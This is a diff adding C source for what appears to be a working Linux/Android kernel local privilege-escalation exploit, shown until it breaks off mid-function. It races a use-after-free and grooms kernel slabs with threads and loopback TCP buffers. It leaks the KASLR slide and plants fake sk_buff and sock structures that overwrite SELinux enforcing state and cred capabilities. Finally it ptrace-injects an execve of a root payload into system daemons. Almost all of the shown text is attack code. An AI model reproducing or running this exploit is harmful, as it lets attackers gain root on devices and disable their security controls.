@@ -1,0 +1,1878 @@
+#define _GNU_SOURCE
+#include <errno.h>
+#include <stddef.h>
+#include <sys/ipc.h>
+#include <sys/msg.h>
+#ifdef __ANDROID__
+/* Bionic only exports SysV message queues from API 26, and Android SELinux
+ * disallows them anyway.  The Ubuntu full-leak path is unused on Android;
+ * provide local stubs so the shared UAR race source links on API 24. */
+static int msgget(key_t key, int flags) { (void)key; (void)flags; errno = ENOSYS; return -1; }
+static int msgsnd(int id, const void *msg, size_t sz, int flags)
+{ (void)id; (void)msg; (void)sz; (void)flags; errno = ENOSYS; return -1; }
+static int msgctl(int id, int cmd, void *buf)
+{ (void)id; (void)cmd; (void)buf; errno = ENOSYS; return -1; }
+#endif
+
+#define FULL_LEAK_LOST_SIZE 1U
+#define FULL_LEAK_AUX_B_SIZE 2048U
+#define main uar_ubuntu_original_main
+#include "uar_race.c"
+#include "uar_params.h"
+#undef main
+
+#include <linux/io_uring.h>
+#include <linux/futex.h>
+#include <poll.h>
+#include <sched.h>
+#include <sys/mman.h>
+#include <sys/syscall.h>
+#include <sys/ptrace.h>
+#include <sys/wait.h>
+#include <sys/uio.h>
+#include <sys/stat.h>
+#include <dirent.h>
+#include <arpa/inet.h>
+#include <netinet/in.h>
+#include <netinet/tcp.h>
+#ifndef NT_PRSTATUS
+#define NT_PRSTATUS 1
+#endif
+
+#ifndef __NR_io_uring_setup
+#define __NR_io_uring_setup 425
+#endif
+
+#define CRED_URING_MAX_FDS 4096U
+#define CRED_URING_PREFILL_PLAIN 2048U
+#define CRED_URING_POST_ATTACHED 24U
+#define CRED_BOUNDARY_PIPES 128U
+#define CRED_BOUNDARY_PIPE_SIZE 131072U
+
+static int cred_uring_fds[CRED_URING_MAX_FDS];
+static unsigned int cred_uring_fds_made;
+static int cred_uring_primary = -1;
+static int cred_post_fds[CRED_URING_POST_ATTACHED];
+static unsigned int cred_post_fds_made;
+
+#define PWN_PASSES 4U
+#define PWN_FAKE_C_OFF 0x000U
+#define PWN_FAKE_D_OFF 0x400U
+#define PWN_FAKE_SOCK_OFF 0x800U
+#define PWN_FAKE_PROTO_OFF 0xc00U
+#define PWN_FAKE_C_SHINFO_OFF 0x200U
+#define PWN_FAKE_D_SHINFO_OFF 0x600U
+
+static unsigned int pwn_pass_count = PWN_PASSES;
+static char pwn_payload_path[256] = UHIDROOT_WORKDIR "/root_payload";
+static char pwn_marker_path[256] = UHIDROOT_WORKDIR "/ROOTED_FLAG";
+static bool stage_a_done;
+static uint64_t stage_a_cred;
+static uint64_t stage_a_sqes;
+static uint64_t stage_a_slide;
+static void *stage_a_sqes_maps[CRED_URING_POST_ATTACHED];
+
+static struct pair stage_b_holder = { .tx = -1, .rx = -1 };
+static int stage_b_holder_open;
+static unsigned long stage_b_prefill_bytes;
+static int stage_b_prefill_chunks;
+static int stage_b_prefill_triggered;
+static unsigned char stage_b_prefill_buf[65536];
+
+static volatile sig_atomic_t step_go;
+
+#define CRED_STACK_SIZE (64U * 1024U)
+#define CRED_MAX_THREADS 1280U
+#define CRED_POST_THREADS 12U
+
+static unsigned char *cred_stack_pool;
+static unsigned int cred_stacks_used;
+static int cred_worker_futex;
+static struct pair cred_groom = { .tx = -1, .rx = -1 };
+
+static int cred_worker(void *opaque)
+{
+	(void)opaque;
+	for (;;)
+		(void)syscall(SYS_futex, &cred_worker_futex,
+			      FUTEX_WAIT_PRIVATE, 0, NULL, NULL, 0);
+	return 0;
+}
+
+static void cred_read_task_stats(unsigned long *active, unsigned long *num)
+{
+	FILE *f = fopen("/proc/slabinfo", "r");
+	char line[1024];
+
+	*active = 0;
+	*num = 0;
+	if (f == NULL)
+		return;
+	while (fgets(line, sizeof(line), f) != NULL) {
+		if (strncmp(line, "task_struct ", 12) == 0) {
+			(void)sscanf(line + 12, "%lu %lu", active, num);
+			break;
+		}
+	}
+	fclose(f);
+}
+
+static int cred_spawn_worker(void)
+{
+	unsigned char *top;
+	int flags = CLONE_VM | CLONE_FS | CLONE_FILES | CLONE_SIGHAND |
+		    CLONE_THREAD | CLONE_SYSVSEM;
+	int tid;
+
+	if (cred_stack_pool == NULL || cred_stacks_used >= CRED_MAX_THREADS)
+		return EAGAIN;
+	top = cred_stack_pool +
+	      (size_t)(cred_stacks_used + 1U) * CRED_STACK_SIZE;
+	top = (unsigned char *)((uintptr_t)top & ~(uintptr_t)15U);
+	errno = 0;
+	tid = clone(cred_worker, top, flags, NULL);
+	if (tid < 0)
+		return errno != 0 ? errno : EAGAIN;
+	cred_stacks_used++;
+	return 0;
+}
+
+static int cred_fill_current_task_slab(unsigned int *spawned,
+				       unsigned int limit)
+{
+	unsigned int round;
+
+	for (round = 0; round < 32U; round++) {
+		bool got_new = false;
+		bool restarted = false;
+		unsigned long active_before, num_before;
+		unsigned long active_after, num_after;
+		unsigned int i;
+
+		while (*spawned < limit) {
+			cred_read_task_stats(&active_before, &num_before);
+			if (cred_spawn_worker() != 0)
+				return EAGAIN;
+			(*spawned)++;
+			cred_read_task_stats(&active_after, &num_after);
+			if (num_after > num_before) {
+				got_new = true;
+				break;
+			}
+		}
+		if (!got_new)
+			return ENOSPC;
+		for (i = 0; i < 5U; i++) {
+			cred_read_task_stats(&active_before, &num_before);
+			if (cred_spawn_worker() != 0)
+				return EAGAIN;
+			(*spawned)++;
+			cred_read_task_stats(&active_after, &num_after);
+			if (num_after > num_before) {
+				restarted = true;
+				break;
+			}
+		}
+		if (!restarted)
+			return 0;
+	}
+	return EBUSY;
+}
+
+static uint64_t cred_read_u64(const unsigned char *data, size_t length,
+			      size_t page_offset)
+{
+	uint64_t value = 0;
+	size_t index;
+
+	if (page_offset < FULL_LEAK_LOST_SIZE)
+		return 0;
+	index = page_offset - FULL_LEAK_LOST_SIZE;
+	if (index > length || length - index < sizeof(value))
+		return 0;
+	memcpy(&value, data + index, sizeof(value));
+	return value;
+}
+
+static void cred_print_payload(const unsigned char *data, ssize_t received)
+{
+	const struct {
+		size_t page_offset;
+		const char *name;
+	} fields[] = {
+		{ g_profile.ts_off_stack, "stack" },
+		{ g_profile.ts_off_sched_class, "sched_class" },
+		{ g_profile.ts_off_group_leader, "group_leader" },
+		{ g_profile.ts_off_thread_group_next, "thread_group_next" },
+		{ g_profile.ts_off_thread_group_prev, "thread_group_prev" },
+		{ g_profile.ts_off_thread_node_next, "thread_node_next" },
+		{ g_profile.ts_off_thread_node_prev, "thread_node_prev" },
+		{ g_profile.ts_off_real_cred, "real_cred" },
+		{ g_profile.ts_off_cred, "cred" },
+	};
+	uint64_t sched_class;
+	uint64_t slide;
+	ssize_t i;
+
+	if (received <= 0) {
+		fprintf(stderr, "STEPSCAN error=%d received=%zd\n",
+			errno, received);
+		return;
+	}
+	for (i = 0; i < (ssize_t)(sizeof(fields) / sizeof(fields[0])); i++) {
+		uint64_t value = cred_read_u64(data, (size_t)received,
+					       fields[i].page_offset);
+
+		fprintf(stderr, "STEPFIELD %s offset=0x%zx value=0x%llx\n",
+			fields[i].name, fields[i].page_offset,
+			(unsigned long long)value);
+	}
+	sched_class = cred_read_u64(data, (size_t)received, g_profile.ts_off_sched_class);
+	slide = sched_class - CRED_SCHED_CLASS_FAIR;
+	fprintf(stderr,
+		"STEPSLIDE sched_class=0x%llx slide=0x%llx kaslr_ok=%d\n",
+		(unsigned long long)sched_class, (unsigned long long)slide,
+		(sched_class >= CRED_SCHED_CLASS_FAIR &&
+		 slide >= DISTINCT_KASLR_ALIGN &&
+		 slide < DISTINCT_KASLR_MAX &&
+		 (slide & (DISTINCT_KASLR_ALIGN - 1U)) == 0) ? 1 : 0);
+	for (i = 0; i < received; i += 32) {
+		ssize_t j;
+
+		fprintf(stderr, "STEPHEX %04zx ", (size_t)i);
+		for (j = 0; j < 32 && i + j < received; j++)
+			fprintf(stderr, "%02x", data[i + j]);
+		fprintf(stderr, "\n");
+	}
+}
+
+static int cred_wait_queued_fast(int descriptor, int required,
+				 uint64_t deadline_ns, int *last_value)
+{
+	for (;;) {
+		struct pollfd descriptor_set = {
+			.fd = descriptor,
+			.events = POLLIN,
+		};
+		int queued = 0;
+		int poll_result;
+
+		if (ioctl(descriptor, FIONREAD, &queued) != 0)
+			return errno;
+		*last_value = queued;
+		if (queued >= required)
+			return 0;
+		if (interrupted != 0 || monotonic_ns() >= deadline_ns)
+			return ETIMEDOUT;
+		poll_result = poll(&descriptor_set, 1, 50);
+		if (poll_result < 0) {
+			if (errno == EINTR)
+				continue;
+			return errno;
+		}
+	}
+}
+
+static int cred_wait_acked_fast(int descriptor, uint64_t deadline_ns,
+				unsigned int *last_unacked)
+{
+	for (;;) {
+		struct tcp_info information;
+		socklen_t size = sizeof(information);
+
+		memset(&information, 0, sizeof(information));
+		if (getsockopt(descriptor, IPPROTO_TCP, TCP_INFO, &information,
+			       &size) != 0)
+			return errno;
+		*last_unacked = information.tcpi_unacked;
+		if (information.tcpi_unacked == 0)
+			return 0;
+		if (interrupted != 0 || monotonic_ns() >= deadline_ns)
+			return ETIMEDOUT;
+	}
+}
+
+static size_t cred_groom_fclone_slab(int descriptor, size_t total_bytes)
+{
+	unsigned char payload[65536];
+	size_t sent_total = 0;
+
+	memset(payload, 'G', sizeof(payload));
+	while (sent_total < total_bytes) {
+		size_t chunk = total_bytes - sent_total;
+		ssize_t sent;
+
+		if (chunk > sizeof(payload))
+			chunk = sizeof(payload);
+		do {
+			sent = send(descriptor, payload, chunk,
+				    MSG_DONTWAIT | MSG_NOSIGNAL);
+		} while (sent < 0 && errno == EINTR);
+		if (sent > 0) {
+			sent_total += (size_t)sent;
+			continue;
+		}
+		if (sent < 0 && (errno == EAGAIN || errno == EWOULDBLOCK))
+			break;
+		break;
+	}
+	return sent_total;
+}
+
+static int cred_uring_setup_entries(unsigned int entries,
+				    unsigned int flags, unsigned int wq_fd)
+{
+	struct io_uring_params params;
+
+	memset(&params, 0, sizeof(params));
+	params.flags = flags;
+	params.wq_fd = wq_fd;
+	params.sq_thread_idle = 60000U;
+	return (int)syscall(__NR_io_uring_setup, entries, &params);
+}
+
+static int cred_uring_setup(unsigned int flags, unsigned int wq_fd)
+{
+	return cred_uring_setup_entries(1U, flags, wq_fd);
+}
+
+static int cred_uring_keep(int descriptor)
+{
+	if (descriptor < 0)
+		return descriptor;
+	if (cred_uring_fds_made >= CRED_URING_MAX_FDS) {
+		(void)close(descriptor);
+		return -EMFILE;
+	}
+	cred_uring_fds[cred_uring_fds_made++] = descriptor;
+	return 0;
+}
+
+static void cred_read_kmalloc2k_stats(unsigned long *active,
+				      unsigned long *num)
+{
+	FILE *f = fopen("/proc/slabinfo", "r");
+	char line[1024];
+
+	*active = 0;
+	*num = 0;
+	if (f == NULL)
+		return;
+	while (fgets(line, sizeof(line), f) != NULL) {
+		if (strncmp(line, "kmalloc-2k ", 11) == 0) {
+			(void)sscanf(line + 11, "%lu %lu", active, num);
+			break;
+		}
+	}
+	fclose(f);
+}
+
+static int cred_consume_exact(int descriptor, size_t length)
+{
+	unsigned char buffer[2048];
+	size_t offset = 0;
+
+	if (length > sizeof(buffer))
+		return EINVAL;
+	while (offset < length) {
+		ssize_t received = recv(descriptor, buffer + offset,
+					length - offset, MSG_DONTWAIT);
+
+		if (received > 0) {
+			offset += (size_t)received;
+			continue;
+		}
+		if (received < 0 && errno == EINTR)
+			continue;
+		return received < 0 ? errno : ECONNRESET;
+	}
+	return 0;
+}
+
+
+static void read_fclone_stats(unsigned long *active, unsigned long *num,
+			      unsigned long *slabs)
+{
+	FILE *f = fopen("/proc/slabinfo", "r");
+	char line[1024];
+
+	*active = 0;
+	*num = 0;
+	*slabs = 0;
+	if (f == NULL)
+		return;
+	while (fgets(line, sizeof(line), f) != NULL) {
+		if (strncmp(line, "skbuff_fclone_cache ", 20) == 0) {
+			char *slabdata = strstr(line, "slabdata");
+
+			(void)sscanf(line + 20, "%lu %lu", active, num);
+			if (slabdata != NULL)
+				(void)sscanf(slabdata + 9, "%lu", slabs);
+			break;
+		}
+	}
+	fclose(f);
+}
+
+static int make_window_holder(struct pair *pair)
+{
+	int listener = -1, tx = -1, rx = -1;
+	int error_number = 0;
+	int one = 1, receive_buffer = 4096, send_buffer = 16 << 20;
+	struct sockaddr_in address;
+	socklen_t address_length = sizeof(address);
+
+	memset(&address, 0, sizeof(address));
+	address.sin_family = AF_INET;
+	address.sin_addr.s_addr = htonl(INADDR_LOOPBACK);
+	address.sin_port = 0;
+	listener = socket(AF_INET, SOCK_STREAM, 0);
+	if (listener < 0) {
+		error_number = errno;
+		goto fail;
+	}
+	(void)setsockopt(listener, SOL_SOCKET, SO_REUSEADDR, &one, sizeof(one));
+	if (setsockopt(listener, SOL_SOCKET, SO_RCVBUF, &receive_buffer,
+		       sizeof(receive_buffer)) != 0) {
+		error_number = errno;
+		goto fail;
+	}
+	if (bind(listener, (struct sockaddr *)&address, sizeof(address)) != 0 ||
+	    listen(listener, 1) != 0) {
+		error_number = errno;
+		goto fail;
+	}
+	if (getsockname(listener, (struct sockaddr *)&address,
+			&address_length) != 0) {
+		error_number = errno;
+		goto fail;
+	}
+	tx = socket(AF_INET, SOCK_STREAM, 0);
+	if (tx < 0) {
+		error_number = errno;
+		goto fail;
+	}
+	(void)setsockopt(tx, IPPROTO_TCP, TCP_NODELAY, &one, sizeof(one));
+	(void)setsockopt(tx, SOL_SOCKET, SO_SNDBUF, &send_buffer,
+			 sizeof(send_buffer));
+	if (connect(tx, (struct sockaddr *)&address, sizeof(address)) != 0) {
+		error_number = errno;
+		goto fail;
+	}
+	rx = accept(listener, NULL, NULL);
+	if (rx < 0) {
+		error_number = errno;
+		goto fail;
+	}
+	close(listener);
+	pair->tx = tx;
+	pair->rx = rx;
+	return 0;
+fail:
+	if (listener >= 0)
+		close(listener);
+	if (tx >= 0)
+		close(tx);
+	if (rx >= 0)
+		close(rx);
+	pair->tx = -1;
+	pair->rx = -1;
+	return error_number != 0 ? error_number : EIO;
+}
+
+static void stage_b_prefill_hook(int cpu)
+{
+	unsigned long active, num, slabs, previous;
+	int chunks = 0, error_number = 0, triggered = 0;
+	ssize_t sent;
+
+	if (!stage_b_holder_open || stage_b_holder.tx < 0)
+		return;
+	read_fclone_stats(&active, &num, &slabs);
+	previous = num;
+	while (chunks < 256) {
+		sent = send(stage_b_holder.tx, stage_b_prefill_buf,
+			    sizeof(stage_b_prefill_buf),
+			    MSG_DONTWAIT | MSG_NOSIGNAL);
+		if (sent != (ssize_t)sizeof(stage_b_prefill_buf)) {
+			error_number = sent < 0 ? errno : EIO;
+			break;
+		}
+		chunks++;
+		stage_b_prefill_bytes += sizeof(stage_b_prefill_buf);
+		read_fclone_stats(&active, &num, &slabs);
+		if (num > previous) {
+			triggered = 1;
+			break;
+		}
+	}
+	stage_b_prefill_chunks = chunks;
+	stage_b_prefill_triggered = triggered;
+	fprintf(stderr,
+		"STEPFPREFILL cpu=%d chunks=%d bytes=%lu trigger=%d active=%lu num=%lu slabs=%lu error=%d\n",
+		cpu, chunks, stage_b_prefill_bytes, triggered, active, num,
+		slabs, error_number);
+	fflush(stderr);
+}
+
+static void stage_b_holder_release(void)
+{
+	unsigned char buffer[65536];
+	unsigned long total = 0;
+	int round, large_buffer = 16 << 20;
+
+	if (!stage_b_holder_open)
+		return;
+	if (stage_b_holder.rx >= 0)
+		(void)setsockopt(stage_b_holder.rx, SOL_SOCKET, SO_RCVBUF,
+				 &large_buffer, sizeof(large_buffer));
+	for (round = 0; round < 20000; round++) {
+		ssize_t received;
+		int wait_us;
+
+		if (stage_b_holder.rx < 0)
+			break;
+		received = recv(stage_b_holder.rx, buffer, sizeof(buffer),
+				MSG_DONTWAIT);
+		if (received > 0) {
+			total += (unsigned long)received;
+			if (total >= stage_b_prefill_bytes)
+				break;
+			continue;
+		}
+		if (received == 0)
+			break;
+		if (errno == EINTR)
+			continue;
+		if (errno != EAGAIN && errno != EWOULDBLOCK)
+			break;
+		wait_us = total == 0 ? 1000 : 20;
+		usleep(wait_us);
+	}
+	if (stage_b_holder.tx >= 0)
+		close(stage_b_holder.tx);
+	if (stage_b_holder.rx >= 0)
+		close(stage_b_holder.rx);
+	fprintf(stderr,
+		"STEPHRELEASE bytes=%lu read=%lu chunks=%d trigger=%d\n",
+		stage_b_prefill_bytes, total, stage_b_prefill_chunks,
+		stage_b_prefill_triggered);
+	fflush(stderr);
+	stage_b_holder.tx = -1;
+	stage_b_holder.rx = -1;
+	stage_b_holder_open = 0;
+	stage_b_prefill_bytes = 0;
+	stage_b_prefill_chunks = 0;
+	stage_b_prefill_triggered = 0;
+}
+
+static void fake_put_u32(unsigned char *page, size_t offset, uint32_t value)
+{
+	memcpy(page + offset, &value, sizeof(value));
+}
+
+static void fake_put_u64(unsigned char *page, size_t offset, uint64_t value)
+{
+	memcpy(page + offset, &value, sizeof(value));
+}
+
+static void build_fake_sqes_page(unsigned char page[4096])
+{
+	uint64_t c = stage_a_sqes + PWN_FAKE_C_OFF;
+	uint64_t d = stage_a_sqes + PWN_FAKE_D_OFF;
+	uint64_t sock = stage_a_sqes + PWN_FAKE_SOCK_OFF;
+	uint64_t proto = stage_a_sqes + PWN_FAKE_PROTO_OFF;
+	uint64_t sock_rfree_jt = g_profile.sym_sock_rfree + stage_a_slide;
+	uint64_t sock_wfree_jt = g_profile.sym_sock_wfree + stage_a_slide;
+	uint64_t selinux_state = g_profile.sym_selinux_state + stage_a_slide;
+	uint64_t selinux_word = selinux_state + g_profile.selinux_state_enforcing_off -
+				g_profile.sock_sk_wmem_alloc_off;
+
+	memset(page, 0, 4096);
+	/* C: sock_rfree fake skb, root of the fake left/right chain. */
+	fake_put_u64(page, PWN_FAKE_C_OFF + g_profile.skb_rb_parent_color_off, 1);
+	fake_put_u64(page, PWN_FAKE_C_OFF + g_profile.skb_rb_right_off, d);
+	fake_put_u64(page, PWN_FAKE_C_OFF + g_profile.skb_rb_left_off, 0);
+	fake_put_u64(page, PWN_FAKE_C_OFF + g_profile.skb_sk_off, sock);
+	fake_put_u64(page, PWN_FAKE_C_OFF + g_profile.skb_destructor_off, sock_rfree_jt);
+	page[PWN_FAKE_C_OFF + g_profile.skb_cloned_off] = 0x05;
+	page[PWN_FAKE_C_OFF + g_profile.skb_active_extensions_off] = 0;
+	fake_put_u32(page, PWN_FAKE_C_OFF + g_profile.skb_end_off, 0);
+	fake_put_u64(page, PWN_FAKE_C_OFF + g_profile.skb_head_off,
+		     c + PWN_FAKE_C_SHINFO_OFF);
+	fake_put_u32(page, PWN_FAKE_C_OFF + g_profile.skb_truesize_off, 0x100000U);
+	fake_put_u32(page, PWN_FAKE_C_OFF + g_profile.skb_users_off, 1);
+	fake_put_u32(page, PWN_FAKE_C_OFF + g_profile.skb_fclone_ref_off, 2);
+	fake_put_u32(page, PWN_FAKE_C_OFF + PWN_FAKE_C_SHINFO_OFF +
+		     g_profile.skb_shinfo_dataref_off, 2);
+
+	/* D: __sock_wfree fake skb; its sk_wmem_alloc lands on selinux_state.enforcing. */
+	fake_put_u64(page, PWN_FAKE_D_OFF + g_profile.skb_rb_parent_color_off, 1);
+	fake_put_u64(page, PWN_FAKE_D_OFF + g_profile.skb_rb_right_off, 0);
+	fake_put_u64(page, PWN_FAKE_D_OFF + g_profile.skb_rb_left_off, 0);
+	fake_put_u64(page, PWN_FAKE_D_OFF + g_profile.skb_sk_off, selinux_word);
+	fake_put_u64(page, PWN_FAKE_D_OFF + g_profile.skb_destructor_off, sock_wfree_jt);
+	page[PWN_FAKE_D_OFF + g_profile.skb_cloned_off] = 0x05;
+	page[PWN_FAKE_D_OFF + g_profile.skb_active_extensions_off] = 0;
+	fake_put_u32(page, PWN_FAKE_D_OFF + g_profile.skb_end_off, 0);
+	fake_put_u64(page, PWN_FAKE_D_OFF + g_profile.skb_head_off,
+		     d + PWN_FAKE_D_SHINFO_OFF);
+	fake_put_u32(page, PWN_FAKE_D_OFF + g_profile.skb_truesize_off, 1);
+	fake_put_u32(page, PWN_FAKE_D_OFF + g_profile.skb_users_off, 1);
+	fake_put_u32(page, PWN_FAKE_D_OFF + g_profile.skb_fclone_ref_off, 2);
+	fake_put_u32(page, PWN_FAKE_D_OFF + PWN_FAKE_D_SHINFO_OFF +
+		     g_profile.skb_shinfo_dataref_off, 2);
+
+	/* Fake sock/proto for sock_rfree. */
+	fake_put_u64(page, PWN_FAKE_SOCK_OFF + g_profile.sock_sk_prot_off, proto);
+	fake_put_u32(page, PWN_FAKE_SOCK_OFF + g_profile.sock_fake_field_e8_off, 0x100000U);
+	fake_put_u32(page, PWN_FAKE_SOCK_OFF + g_profile.sock_fake_field_100_off, 0x100000U);
+	fake_put_u64(page, PWN_FAKE_PROTO_OFF + g_profile.proto_fake_field_e8_off,
+		     stage_a_cred + g_profile.cred_cap_permitted_off);
+}
+
+static bool stage_a_prepare_control_page(void)
+{
+	unsigned char page[4096];
+	unsigned int i;
+
+	if (cred_post_fds_made < 16U || stage_a_sqes == 0 ||
+	    (stage_a_sqes & 0xfffU) != 0)
+		return false;
+	build_fake_sqes_page(page);
+	for (i = 0; i < cred_post_fds_made; i++) {
+		void *mapping = mmap(NULL, 4096, PROT_READ | PROT_WRITE,
+				     MAP_SHARED, cred_post_fds[i],
+				     IORING_OFF_SQES);
+		if (mapping == MAP_FAILED)
+			return false;
+		memcpy(mapping, page, sizeof(page));
+		stage_a_sqes_maps[i] = mapping;
+	}
+	return true;
+}
+
+struct pwn_inject_regs {
+	unsigned long regs[31];
+	unsigned long sp;
+	unsigned long pc;
+	unsigned long pstate;
+};
+
+static int pwn_read_remote(pid_t pid, unsigned long address, void *buffer,
+			   size_t length)
+{
+	struct iovec local = { .iov_base = buffer, .iov_len = length };
+	struct iovec remote = { .iov_base = (void *)address, .iov_len = length };
+	ssize_t got = process_vm_readv(pid, &local, 1, &remote, 1, 0);
+
+	return got == (ssize_t)length ? 0 : -1;
+}
+
+static int pwn_write_remote(pid_t pid, unsigned long address,
+			    const void *buffer, size_t length)
+{
+	const unsigned char *bytes = buffer;
+	size_t done = 0;
+
+	while (done < length) {
+		unsigned long at = address + done;
+		size_t left = length - done;
+
+		if (left >= 8 && (at & 7U) == 0) {
+			unsigned long value = 0;
+
+			memcpy(&value, bytes + done, 8);
+			if (ptrace(PTRACE_POKEDATA, pid, (void *)at,
+				   (void *)value) < 0)
+				return -1;
+			done += 8;
+			continue;
+		}
+		if ((at & 7U) == 0) {
+			unsigned long value = 0;
+			size_t count = left < 8 ? left : 8;
+
+			memcpy(&value, bytes + done, count);
+			if (ptrace(PTRACE_POKEDATA, pid, (void *)at,
+				   (void *)value) < 0)
+				return -1;
+			done += count;
+			continue;
+		}
+		{
+			unsigned long base = at & ~7UL;
+			size_t offset = at - base;
+			size_t count = 8 - offset;
+			unsigned long value;
+
+			if (count > left)
+				count = left;
+			errno = 0;
+			value = (unsigned long)ptrace(PTRACE_PEEKDATA, pid,
+						      (void *)base, 0);
+			if (errno != 0)
+				return -1;
+			memcpy((unsigned char *)&value + offset,
+			       bytes + done, count);
+			if (ptrace(PTRACE_POKEDATA, pid, (void *)base,
+				   (void *)value) < 0)
+				return -1;
+			done += count;
+		}
+	}
+	return 0;
+}
+
+static unsigned long pwn_find_svc_gadget(pid_t pid)
+{
+	char path[64], line[512];
+	FILE *maps;
+	unsigned long found = 0;
+	unsigned char *buffer = malloc(1U << 20);
+
+	if (buffer == NULL)
+		return 0;
+	snprintf(path, sizeof(path), "/proc/%d/maps", pid);
+	maps = fopen(path, "r");
+	if (maps == NULL) {
+		free(buffer);
+		return 0;
+	}
+	while (fgets(line, sizeof(line), maps) != NULL) {
+		unsigned long start, end;
+		char perms[8];
+		unsigned long address;
+		size_t chunk;
+
+		if (sscanf(line, "%lx-%lx %7s", &start, &end, perms) < 3 ||
+		    strchr(perms, 'x') == NULL)
+			continue;
+		if (end - start > (1UL << 24))
+			end = start + (1UL << 24);
+		for (address = start; address < end; address += chunk) {
+			size_t i;
+
+			chunk = end - address;
+			if (chunk > (1U << 20))
+				chunk = 1U << 20;
+			if (pwn_read_remote(pid, address, buffer, chunk) != 0)
+				break;
+			for (i = 0; i + 4 <= chunk; i += 4) {
+				uint32_t word;
+
+				memcpy(&word, buffer + i, 4);
+				if (word == 0xd4000001U) {
+					found = address + i;
+					break;
+				}
+			}
+			if (found != 0)
+				break;
+		}
+		if (found != 0)
+			break;
+	}
+	fclose(maps);
+	free(buffer);
+	return found;
+}
+
+static int pwn_inject_execve(pid_t pid, const char *path, char *const argv[])
+{
+	int status = 0;
+	struct pwn_inject_regs regs;
+	struct iovec iov = { .iov_base = &regs, .iov_len = sizeof(regs) };
+	unsigned long gadget, remote, path_address, argv_address;
+	unsigned char *blob;
+	size_t total = 0, off = 0, argc = 0, i;
+	unsigned long arg_addresses[16];
+
+	memset(&regs, 0, sizeof(regs));
+	if (ptrace(PTRACE_ATTACH, pid, 0, 0) != 0)
+		return -1;
+	if (waitpid(pid, &status, 0) < 0 ||
+	    ptrace(PTRACE_GETREGSET, pid, (void *)NT_PRSTATUS, &iov) != 0) {
+		(void)ptrace(PTRACE_DETACH, pid, 0, 0);
+		return -1;
+	}
+	gadget = pwn_find_svc_gadget(pid);
+	if (gadget == 0) {
+		(void)ptrace(PTRACE_DETACH, pid, 0, 0);
+		return -1;
+	}
+	total = (strlen(path) + 1 + 7U) & ~7UL;
+	while (argv[argc] != NULL && argc < 15)
+		argc++;
+	for (i = 0; i < argc; i++)
+		total += (strlen(argv[i]) + 1 + 7U) & ~7UL;
+	total = (total + 7U) & ~7UL;
+	{
+		size_t argv_offset = total;
+
+		total += (argc + 1U) * 8U;
+		if (total > 0x1800U)
+			goto fail;
+		blob = calloc(1, total);
+		if (blob == NULL)
+			goto fail;
+		remote = (regs.sp - 0x2000U) & ~7UL;
+		path_address = remote;
+		memcpy(blob, path, strlen(path) + 1);
+		off = (strlen(path) + 1 + 7U) & ~7UL;
+		for (i = 0; i < argc; i++) {
+			arg_addresses[i] = remote + off;
+			memcpy(blob + off, argv[i], strlen(argv[i]) + 1);
+			off += (strlen(argv[i]) + 1 + 7U) & ~7UL;
+		}
+		for (i = 0; i < argc; i++)
+			memcpy(blob + argv_offset + i * 8U,
+			       &arg_addresses[i], 8);
+		argv_address = remote + argv_offset;
+		if (pwn_write_remote(pid, remote, blob, total) != 0) {
+			free(blob);
+			goto fail;
+		}
+		free(blob);
+	}
+	regs.regs[0] = path_address;
+	regs.regs[1] = argv_address;
+	regs.regs[2] = 0;
+	regs.regs[8] = 221;
+	regs.pc = gadget;
+	if (ptrace(PTRACE_SETREGSET, pid, (void *)NT_PRSTATUS, &iov) != 0)
+		goto fail;
+	(void)ptrace(PTRACE_DETACH, pid, 0, 0);
+	return 0;
+fail:
+	(void)ptrace(PTRACE_DETACH, pid, 0, 0);
+	return -1;
+}
+
+static int pwn_read_self_caps(uint64_t *cap_effective_value,
+			      int *enforcing_value)
+{
+	FILE *f = fopen("/proc/self/status", "r");
+	char line[512];
+	uint64_t effective = 0;
+	int enforcing = -1;
+
+	if (f != NULL) {
+		while (fgets(line, sizeof(line), f) != NULL) {
+			if (strncmp(line, "CapEff:", 7) == 0)
+				(void)sscanf(line + 7, "%llx",
+					     (unsigned long long *)&effective);
+		}
+		fclose(f);
+	}
+	f = fopen("/sys/fs/selinux/enforce", "r");
+	if (f != NULL) {
+		int value = -1;
+		if (fscanf(f, "%d", &value) == 1)
+			enforcing = value;
+		fclose(f);
+	}
+	*cap_effective_value = effective;
+	*enforcing_value = enforcing;
+	return 0;
+}
+
+static int pwn_read_status_field(pid_t pid, const char *name,
+				 int *uid, int *seccomp, char *name_out,
+				 size_t name_size)
+{
+	char path[64], line[512];
+	FILE *f;
+	int got_uid = -1, got_seccomp = -1;
+
+	snprintf(path, sizeof(path), "/proc/%d/status", (int)pid);
+	f = fopen(path, "r");
+	if (f == NULL)
+		return -1;
+	while (fgets(line, sizeof(line), f) != NULL) {
+		if (strncmp(line, "Name:", 5) == 0 && name_out != NULL) {
+			(void)sscanf(line + 5, "%*[ \t]%63s", name_out);
+		} else if (strncmp(line, "Uid:", 4) == 0) {
+			(void)sscanf(line + 4, "%d", &got_uid);
+		} else if (strncmp(line, "Seccomp:", 8) == 0) {
+			(void)sscanf(line + 8, "%d", &got_seccomp);
+		}
+	}
+	fclose(f);
+	*uid = got_uid;
+	*seccomp = got_seccomp;
+	return name_out != NULL ? 0 : 0;
+}
+
+int pwn_root_via_ptrace(void)
+{
+	static const char *preferred[] = {
+		"ueventd", "update_engine", "msm_irqbalance",
+		"nt_key_monitor", "qcom-system-daemon"
+	};
+	char *argv[] = { pwn_payload_path, "--serve", NULL };
+	pid_t me = getpid();
+	unsigned int pass;
+
+	for (pass = 0; pass < 2; pass++) {
+		DIR *directory = opendir("/proc");
+		struct dirent *entry;
+
+		if (directory == NULL)
+			return -1;
+		while ((entry = readdir(directory)) != NULL) {
+			pid_t pid;
+			char *end;
+			char name[64] = { 0 }, cmdline[256] = { 0 };
+			int uid = -1, seccomp = -1, matched = 0;
+			unsigned int i;
+			FILE *f;
+			char status_path[64];
+			ssize_t size;
+
+			if (entry->d_name[0] < '0' || entry->d_name[0] > '9')
+				continue;
+			pid = (pid_t)strtol(entry->d_name, &end, 10);
+			if (*end != '\0' || pid <= 1 || pid == me)
+				continue;
+			pwn_read_status_field(pid, "status", &uid, &seccomp,
+					      name, sizeof(name));
+			if (uid != 0 || seccomp != 0 ||
+			    !strcmp(name, "adbd") || !strcmp(name, "init"))
+				continue;
+			snprintf(status_path, sizeof(status_path),
+				 "/proc/%d/cmdline", (int)pid);
+			f = fopen(status_path, "r");
+			if (f == NULL)
+				continue;
+			size = fread(cmdline, 1, sizeof(cmdline) - 1, f);
+			fclose(f);
+			if (size <= 0)
+				continue; /* kernel thread */
